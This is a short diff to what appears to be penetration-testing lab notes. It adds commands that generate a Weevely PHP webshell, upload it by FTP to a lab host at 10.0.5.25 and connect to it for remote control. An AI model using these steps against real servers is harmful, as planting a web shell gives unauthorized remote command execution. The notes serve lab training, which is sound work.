@@ -19,6 +19,19 @@ Weevely is a stealthy PHP webshell tool used in penetration testing that generat
 ### Generate your password
 
 ```bash
-
+weevely generate <your_password> ~/webshell/champ_agent.php
 ```
 
+### Upload the champ_agent.php file to pippin
+
+```bash
+ftp 10.0.5.25
+cd upload 
+put champ_agent.php
+```
+
+### Connect with weevely 
+
+```bash
+weevely http://10.0.5.25/upload/champ_agent.php <yourpassword>
+```
